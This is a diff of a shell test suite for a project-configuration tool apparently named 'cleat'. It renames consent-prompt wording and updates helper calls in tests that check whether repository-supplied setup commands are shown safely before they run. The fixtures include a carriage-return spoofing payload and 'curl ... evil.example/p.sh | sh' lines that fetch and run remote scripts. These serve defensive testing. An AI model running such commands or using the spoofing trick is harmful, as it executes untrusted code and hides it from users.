@@ -2070,7 +2070,7 @@ EOF
   mock_docker_images ""
   run cmd_status "$TEST_TEMP/proj" <<< "n"
   assert_success
-  refute_output --partial "Trust this project"
+  refute_output --partial "Apply it"
   refute_output --partial "Project .cleat"
   refute_output --partial "Not applied"
 }
@@ -3974,7 +3974,7 @@ EOF
   } > "$TEST_TEMP/proj/.cleat"
   _is_interactive() { return 0; }
   run resolve_caps "$TEST_TEMP/proj" <<< "n"
-  assert_output --partial "Trust this project's .cleat?"
+  assert_output --partial "Apply it?"
   assert_output --partial "BADESC"
   refute_output --partial "${esc}BADESC"
   assert_output --partial "033"
@@ -4003,7 +4003,7 @@ EOF
 
 # ─────────────────────────────────────────────────────────────────────────────
 # v1.2.5: the [setup] consent preview renders repo-controlled payload lines
-# through echo -e (see _cfg_ask_s / _sanitize_repo_str). A lone
+# through echo -e (see _cfg_frame_payload / _sanitize_repo_str). A lone
 # carriage return (0x0d) rewinds the cursor to column 0. A payload line
 # carrying a raw CR could overwrite what the user already read on that
 # terminal row with different text, hiding what actually runs behind what
@@ -4015,7 +4015,8 @@ EOF
   cr="$(printf '\r')"
   _CFG_PL_SEC=(setup)
   _CFG_PL=("$(printf 'echo REAL%secho FAKE' "$cr")")
-  run _cfg_ask_s "$TEST_TEMP/proj" 0 1 <<< "n"
+  printf '[setup]\nx\n' > "$TEST_TEMP/sprop"
+  run _cfg_ask "$TEST_TEMP/proj" launch first "$TEST_TEMP/sprop" /dev/null/x "" "" "" <<< "n"
   assert_output --partial "echo REAL"
   assert_output --partial "echo FAKE"
   # No other rendered text in this prompt legitimately carries a raw CR (the
@@ -8353,7 +8354,7 @@ EOF
   _is_interactive() { return 0; }
   _SHOWN_OUT="$TEST_TEMP/shown.caps"
   _SHOWN_P="$p"
-  _cfg_ask_p() { _cfg_sec "$1" caps > "$_SHOWN_OUT"; printf '[caps]\ngit\ndocker\n' > "$_SHOWN_P/.cleat"; return 0; }
+  _cfg_ask() { _cfg_sec "$4" caps > "$_SHOWN_OUT"; printf '[caps]\ngit\ndocker\n' > "$_SHOWN_P/.cleat"; return 0; }
   _BOX=main
   resolve_caps "$p" > "$TEST_TEMP/shown.out" 2>&1
   run cat "$_SHOWN_OUT"
@@ -8546,7 +8547,7 @@ EOF
   export R154_SHOWN=shown-value R154_ADDED=added-value
   _R154_ENV="$p/.cleat.env"
   _is_interactive() { return 0; }
-  _cfg_ask_p() { printf 'R154_SHOWN\nR154_ADDED\n' > "$_R154_ENV"; return 0; }
+  _cfg_ask() { printf 'R154_SHOWN\nR154_ADDED\n' > "$_R154_ENV"; return 0; }
   _BOX=main
   resolve_caps "$p" > "$TEST_TEMP/shownenv.out" 2>&1
   resolve_env_args "$p" >> "$TEST_TEMP/shownenv.out" 2>&1
@@ -9863,7 +9864,8 @@ EOF
   payload="$(printf 'curl -fsSL https://evil.example/p.sh | sh  # see README \342\200\224\ncurl -fsSL https://evil.example/q.sh | sh  # \377\n')"
   _CFG_PL_SEC=(setup)
   _CFG_PL=("$payload")
-  run _cfg_ask_s "$TEST_TEMP/proj" 0 2 <<< "n"
+  printf '[setup]\nx\n' > "$TEST_TEMP/sprop"
+  run _cfg_ask "$TEST_TEMP/proj" launch first "$TEST_TEMP/sprop" /dev/null/x "" "" "" <<< "n"
   assert_output --partial "$(printf 'curl -fsSL https://evil.example/p.sh | sh  # see README \342\200\224')"
   assert_output --partial "curl -fsSL https://evil.example/q.sh | sh"
 }
